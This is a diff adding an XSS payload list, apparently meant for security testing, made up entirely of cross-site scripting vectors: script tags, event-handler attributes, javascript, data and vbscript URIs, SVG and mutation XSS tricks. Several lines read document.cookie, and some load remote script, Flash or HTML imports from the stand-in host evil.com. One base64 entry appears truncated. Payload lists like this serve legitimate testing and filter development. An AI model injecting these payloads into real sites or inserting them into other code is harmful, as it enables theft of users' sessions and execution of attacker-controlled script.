@@ -1,0 +1,92 @@
+# XSS Payloads Collection
+# ========================
+# Comprehensive list of XSS attack vectors for testing
+
+# Basic Script Tags
+<script>alert('XSS')</script>
+<script>alert("XSS")</script>
+<script>alert(document.cookie)</script>
+<script src="http://evil.com/xss.js"></script>
+<script>eval('alert("XSS")')</script>
+
+# Event Handlers
+<img src=x onerror=alert('XSS')>
+<img src="x" onerror="alert('XSS')">
+<svg onload=alert('XSS')>
+<body onload=alert('XSS')>
+<input onfocus=alert('XSS') autofocus>
+<input onblur=alert('XSS') autofocus>
+<select onfocus=alert('XSS') autofocus>
+<textarea onfocus=alert('XSS') autofocus>
+<keygen onfocus=alert('XSS') autofocus>
+<video><source onerror="alert('XSS')">
+<audio src=x onerror=alert('XSS')>
+<marquee onstart=alert('XSS')>
+<meter onmouseover=alert('XSS')>0</meter>
+<details open ontoggle=alert('XSS')>
+<marquee loop=1 onend=alert('XSS')>XSS</marquee>
+
+# JavaScript URIs
+javascript:alert('XSS')
+javascript:alert(document.cookie)
+jav&#97;script:alert('XSS')
+java%09script:alert('XSS')
+java\nscript:alert('XSS')
+
+# Data URIs
+data:text/html,<script>alert('XSS')</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=
+data:text/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjxzY3JpcHQ+YWxlcnQoJ1hTUycpPC9zY3JpcHQ+PC92Z
+
+# Expression (IE CSS)
+<div style="expression(alert('XSS'))">
+<img style="x:expression(alert('XSS'))">
+<style>#test{x:expression(alert('XSS'))}</style>
+
+# VBScript
+vbscript:msgbox("XSS")
+vbscript:alert(document.cookie)
+
+# SVG/XML
+<svg><script>alert('XSS')</script></svg>
+<svg><script>alert(String.fromCharCode(88,83,83))</script></svg>
+<xml><script>alert('XSS')</script></xml>
+<svg><a><animate attributeName="href" values="javascript:alert('XSS')"/><text y="20">XSS</text></a></svg>
+
+# Object/Embed/Applet
+<object data="http://evil.com/evil.swf">
+<embed src="http://evil.com/evil.swf">
+<applet code="Evil.class">
+
+# Form-based
+<form action="javascript:alert('XSS')"><input type="submit">
+<form><input onfocus=alert('XSS') autofocus>
+
+# Meta Refresh
+<meta http-equiv="refresh" content="0;javascript:alert('XSS')">
+
+# Link Stylesheet
+<link rel="import" href="http://evil.com/xss.html">
+
+# Base64 in img src
+<img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAUA
+AAAFCAYAAACNbyblAAAAHElEQVQI12P4//8/w38GIAXDIBKE0DHxgljNBAAO
+9TXL0Y4OHwAAAABJRU5ErkJggg==" onerror="alert('XSS')">
+
+# Polish Notation
+<script>+alert('XSS')</script>
+<script>alert.apply(null,['XSS'])</script>
+<script>window['alert']('XSS')</script>
+
+# HTML5 Features
+<video/poster/onerror=alert('XSS')>
+<video><source/onerror="alert('XSS')">
+<audio src=x onerror=alert('XSS')>
+<body/source/onerror=alert('XSS')>
+<svg/source/onerror=alert('XSS')>
+
+# Mutation XSS
+<noscript><p title="</noscript><img src=x onerror=alert('XSS')>">
+
+# mXSS (Mutation XSS)
+<math><mtext><table><mglyph><style><img src=x onerror=alert('XSS')></style></mglyph></table></math>
